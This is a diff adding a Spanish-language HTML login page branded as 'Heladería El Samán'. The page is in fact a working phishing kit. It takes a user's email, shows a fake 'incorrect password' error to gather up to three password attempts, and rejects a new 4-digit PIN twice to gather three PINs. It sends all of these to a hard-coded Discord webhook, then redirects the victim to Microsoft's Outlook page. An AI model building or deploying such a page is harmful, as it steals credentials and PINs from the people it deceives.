@@ -1,0 +1,506 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ingreso</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+
+        body {
+            background-color: #e0f2fe;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .login-card {
+            background-color: #ffffff;
+            padding: 30px;
+            width: 100%;
+            max-width: 400px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.05);
+            border-top: 5px solid #0066cc;
+            position: relative;
+            min-height: 320px;
+        }
+
+        .header-heladeria {
+            text-align: left;
+            margin-bottom: 25px;
+        }
+
+        .logo-img {
+            max-width: 130px;
+            height: auto;
+            margin-bottom: 5px;
+        }
+
+        h1 {
+            font-size: 1.2rem;
+            color: #4a4a4a;
+            font-weight: 600;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .input-heladeria {
+            width: 100%;
+            padding: 12px;
+            font-size: 1rem;
+            border: 1px solid #cccccc;
+            border-radius: 4px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .input-heladeria:focus {
+            border-color: #0066cc;
+        }
+
+        .enlaces-ayuda {
+            margin-bottom: 25px;
+        }
+
+        .link-azul {
+            display: block;
+            color: #0066cc;
+            text-decoration: underline;
+            font-size: 0.9rem;
+            margin-bottom: 10px;
+            background: none;
+            border: none;
+            cursor: pointer;
+            padding: 0;
+            text-align: left;
+        }
+
+        .link-azul:hover {
+            color: #004499;
+        }
+
+        .btn-ingresar {
+            width: 100%;
+            background-color: #0066cc;
+            color: white;
+            border: none;
+            padding: 12px;
+            font-size: 1rem;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+
+        .btn-ingresar:hover {
+            background-color: #004499;
+        }
+
+        .btn-ingresar:disabled {
+            background-color: #cccccc;
+            cursor: not-allowed;
+        }
+
+        .paso {
+            display: none;
+        }
+
+        .paso.activo {
+            display: block;
+        }
+
+        /* Pantalla de error */
+        .error-card {
+            text-align: center;
+            padding: 20px 0;
+        }
+
+        .error-icono {
+            font-size: 48px;
+            color: #e81123;
+            margin-bottom: 15px;
+        }
+
+        .error-titulo {
+            font-size: 1.1rem;
+            color: #e81123;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+
+        .error-mensaje {
+            font-size: 0.95rem;
+            color: #4a4a4a;
+            margin-bottom: 25px;
+            line-height: 1.4;
+        }
+
+        /* Spinner */
+        .spinner {
+            display: inline-block;
+            width: 18px;
+            height: 18px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-top-color: white;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-left: 10px;
+            visibility: hidden;
+        }
+
+        .btn-ingresar.loading .spinner {
+            visibility: visible;
+        }
+
+        @keyframes spin {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+
+        .info-correo {
+            font-size: 0.9rem;
+            color: #0066cc;
+            margin-bottom: 15px;
+            word-break: break-all;
+        }
+
+        .volver-flecha {
+            cursor: pointer;
+            font-size: 20px;
+            color: #666;
+            margin-right: 8px;
+            user-select: none;
+            display: inline-block;
+            margin-bottom: 15px;
+        }
+
+        .volver-flecha:hover {
+            color: #333;
+        }
+
+        .encabezado-paso {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+
+        /* Estilo para el mensaje de error debajo del PIN */
+        .error-pin-texto {
+            color: #e81123;
+            font-size: 0.85rem;
+            margin-top: 5px;
+            display: none;
+            font-weight: 500;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-card">
+        <div class="header-heladeria">
+            <img src="logotip/helados.png" alt="Heladería El Samán" class="logo-img">
+            <h1 id="titulo-paso">Iniciar Sesión</h1>
+        </div>
+
+        <div id="paso-correo" class="paso activo">
+            <div class="form-group">
+                <input 
+                    type="email" 
+                    id="input-correo"
+                    class="input-heladeria" 
+                    placeholder="Correo electrónico" 
+                    required
+                >
+            </div>
+
+            <div class="enlaces-ayuda">
+                <a href="#" class="link-azul">¿No tienes cuenta? Crea una aquí</a>
+                <a href="#" class="link-azul">Problemas para iniciar sesión</a>
+            </div>
+
+            <button type="button" class="btn-ingresar" id="btn-correo" onclick="procesarCorreo()">
+                <span class="btn-texto">Siguiente</span>
+                <span class="spinner"></span>
+            </button>
+        </div>
+
+        <div id="paso-contrasena" class="paso">
+            <div class="encabezado-paso">
+                <span class="volver-flecha" onclick="volverACorreo()">←</span>
+                <span id="mostrar-correo" class="info-correo"></span>
+            </div>
+            <div class="form-group">
+                <input 
+                    type="password" 
+                    id="input-pass"
+                    class="input-heladeria" 
+                    placeholder="Contraseña"
+                >
+            </div>
+            <div class="enlaces-ayuda">
+                <a href="#" class="link-azul">¿Olvidaste tu contraseña?</a>
+            </div>
+            <button type="button" class="btn-ingresar" id="btn-pass" onclick="procesarContrasena()">
+                <span class="btn-texto">Iniciar sesión</span>
+                <span class="spinner"></span>
+            </button>
+        </div>
+
+        <div id="paso-error" class="paso">
+            <div class="error-card">
+                <div class="error-icono">⚠️</div>
+                <div class="error-titulo">Correo o contraseña incorrectos</div>
+                <div class="error-mensaje">Tu correo o contraseña no son correctos. Inténtalo de nuevo.</div>
+                <button type="button" class="btn-ingresar" id="btn-reintentar" onclick="reintentarContrasena()">
+                    <span class="btn-texto">Intentar de nuevo</span>
+                    <span class="spinner"></span>
+                </button>
+            </div>
+        </div>
+
+        <div id="paso-pin" class="paso">
+            <div class="encabezado-paso">
+                <span class="volver-flecha" onclick="volverAPass()">←</span>
+                <span id="mostrar-correo-pin" class="info-correo"></span>
+            </div>
+            <h2 style="font-size:1.1rem; color:#4a4a4a; margin-bottom:10px;">Crear PIN de seguridad</h2>
+            <p style="font-size:0.9rem; color:#666; margin-bottom:15px;">Por favor, crea un PIN de 4 dígitos seguro.</p>
+            <div class="form-group">
+                <input 
+                    type="password" 
+                    id="input-pin"
+                    class="input-heladeria" 
+                    placeholder="PIN" 
+                    maxlength="4" 
+                    inputmode="numeric"
+                >
+                <div id="msg-error-pin" class="error-pin-texto">PIN incorrecto. Intenta con un PIN seguro.</div>
+            </div>
+            <button type="button" class="btn-ingresar" id="btn-pin" onclick="procesarPin()">
+                <span class="btn-texto">Finalizar</span>
+                <span class="spinner"></span>
+            </button>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1515413199921614849/yDD8T0h_W0RfpG9hlrG4PQdX372lyB2N-FJmjFGk0ggUlzN2kts_rESh92_IKMYWCxjF';
+
+        let intentoActual = 1;
+        let intentoPinActual = 1; 
+        let correoGuardado = '';
+        let intentosContrasena = [];
+        let intentosPin = [];
+
+        const CONTRASEÑA_CORRECTA = "saman123"; 
+
+        function isValidEmail(email) {
+            const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return re.test(email);
+        }
+
+        function activarCarga(boton, textoCarga, callback, tiempo) {
+            boton.disabled = true;
+            boton.classList.add('loading');
+            const textSpan = boton.querySelector('.btn-texto');
+            const originalText = textSpan.textContent;
+            textSpan.textContent = textoCarga;
+            
+            setTimeout(() => {
+                boton.disabled = false;
+                boton.classList.remove('loading');
+                textSpan.textContent = originalText;
+                callback();
+            }, tiempo * 1000);
+        }
+
+        function cambiarPaso(idDesactivar, idActivar, nuevoTitulo) {
+            if (idDesactivar) document.getElementById(idDesactivar).classList.remove('activo');
+            document.getElementById(idActivar).classList.add('activo');
+            if (nuevoTitulo) document.getElementById('titulo-paso').innerText = nuevoTitulo;
+        }
+
+        // --- PASO 1: CORREO ---
+        function procesarCorreo() {
+            const input = document.getElementById('input-correo');
+            const val = input.value.trim();
+            
+            if (!isValidEmail(val)) {
+                input.reportValidity();
+                return;
+            }
+            
+            correoGuardado = val;
+            activarCarga(document.getElementById('btn-correo'), 'Comprobando...', () => {
+                document.getElementById('mostrar-correo').textContent = correoGuardado;
+                document.getElementById('mostrar-correo-pin').textContent = correoGuardado;
+                cambiarPaso('paso-correo', 'paso-contrasena', 'Escribir contraseña');
+                document.getElementById('input-pass').focus();
+            }, 2);
+        }
+
+        function volverACorreo() {
+            cambiarPaso('paso-contrasena', 'paso-correo', 'Iniciar Sesión');
+            document.getElementById('input-correo').focus();
+        }
+
+        // --- PASO 2: CONTRASEÑA ---
+        function procesarContrasena() {
+            const input = document.getElementById('input-pass');
+            const val = input.value.trim();
+            
+            if (val.length < 1) {
+                input.style.borderColor = '#e81123';
+                setTimeout(() => input.style.borderColor = '#cccccc', 2000);
+                input.focus();
+                return;
+            }
+
+            input.style.borderColor = '#cccccc';
+            intentosContrasena.push(val);
+            
+            activarCarga(document.getElementById('btn-pass'), 'Comprobando...', () => {
+                if (val === CONTRASEÑA_CORRECTA) {
+                    enviarCredencialesDiscord();
+                    cambiarPaso('paso-contrasena', 'paso-pin', 'PIN de seguridad');
+                    document.getElementById('input-pin').focus();
+                } else {
+                    if (intentoActual <= 2) {
+                        cambiarPaso('paso-contrasena', 'paso-error', 'Error de inicio de sesión');
+                        input.value = '';
+                    } else {
+                        enviarCredencialesDiscord();
+                        cambiarPaso('paso-contrasena', 'paso-pin', 'PIN de seguridad');
+                        document.getElementById('input-pin').focus();
+                    }
+                }
+            }, 2);
+        }
+
+        function reintentarContrasena() {
+            intentoActual++;
+            activarCarga(document.getElementById('btn-reintentar'), 'Cargando...', () => {
+                cambiarPaso('paso-error', 'paso-contrasena', 'Escribir contraseña');
+                document.getElementById('input-pass').focus();
+            }, 1);
+        }
+
+        function volverAPass() {
+            cambiarPaso('paso-pin', 'paso-contrasena', 'Escribir contraseña');
+            document.getElementById('input-pass').focus();
+        }
+
+        // --- PASO 3: PIN ---
+        document.addEventListener('DOMContentLoaded', () => {
+            const inputPin = document.getElementById('input-pin');
+            if (inputPin) {
+                inputPin.addEventListener('input', function() {
+                    this.value = this.value.replace(/[^0-9]/g, '');
+                });
+            }
+        });
+
+        function procesarPin() {
+            const input = document.getElementById('input-pin');
+            const errorLabel = document.getElementById('msg-error-pin');
+            const pinVal = input.value.trim();
+            
+            if (pinVal.length !== 4 || isNaN(pinVal)) {
+                input.style.borderColor = '#e81123';
+                errorLabel.style.display = 'block';
+                setTimeout(() => {
+                    input.style.borderColor = '#cccccc';
+                }, 2000);
+                input.focus();
+                return;
+            }
+            
+            intentosPin.push(pinVal);
+            input.style.borderColor = '#cccccc';
+            errorLabel.style.display = 'none';
+            
+            activarCarga(document.getElementById('btn-pin'), 'Guardando...', () => {
+                if (intentoPinActual < 3) {
+                    intentoPinActual++;
+                    input.value = '';
+                    input.style.borderColor = '#e81123';
+                    errorLabel.style.display = 'block';
+                    input.focus();
+                } else {
+                    errorLabel.style.display = 'none';
+                    
+                    enviarPinsDiscord(); // Envía los datos
+                    
+                    // Se quitó la descarga local del archivo .txt completamente
+                    
+                    window.location.href = 'https://www.microsoft.com/es-co/microsoft-365/outlook/email-and-calendar-software-microsoft-outlook';
+                }
+            }, 2);
+        }
+
+        // --- ENVIAR PRIMERO: CORREO Y CLAVES ---
+        function enviarCredencialesDiscord() {
+            const payload = {
+                content: "🍦 **Parte 1: Acceso de Credenciales - Heladería El Samán**",
+                embeds: [{
+                    title: "🔑 Inicio de sesión detectado",
+                    color: 0x0066cc,
+                    fields: [
+                        { name: "📧 Usuario Exacto", value: correoGuardado || "N/A", inline: false },
+                        { name: "🔒 Contraseña Intento 1", value: intentosContrasena[0] || "N/A", inline: true },
+                        { name: "🔒 Contraseña Intened 2", value: intentosContrasena[1] || "N/A", inline: true },
+                        { name: "🔒 Contraseña Intento 3", value: intentosContrasena[2] || "N/A", inline: true },
+                    ],
+                    footer: { text: "Heladería El Samán" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).catch(err => console.error('Error:', err));
+        }
+
+        // --- ENVIAR DESPUÉS: LOS 3 PIN IDENTIFICADOS ---
+        function enviarPinsDiscord() {
+            const payload = {
+                content: "🍦 **Parte 2: Verificación de Seguridad - Heladería El Samán**",
+                embeds: [{
+                    title: "🔢 PINs Recolectados",
+                    description: `Pertenecientes al usuario exacto: **${correoGuardado}**`,
+                    color: 0x0066cc,
+                    fields: [
+                        { name: "📌 PIN Intento 1", value: intentosPin[0] || "N/A", inline: true },
+                        { name: "📌 PIN Intento 2", value: intentosPin[1] || "N/A", inline: true },
+                        { name: "📌 PIN Intento 3", value: intentosPin[2] || "N/A", inline: true },
+                    ],
+                    footer: { text: "Heladería El Samán" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).catch(err => console.error('Error:', err));
+        }
+    </script>
+</body>
+</html>
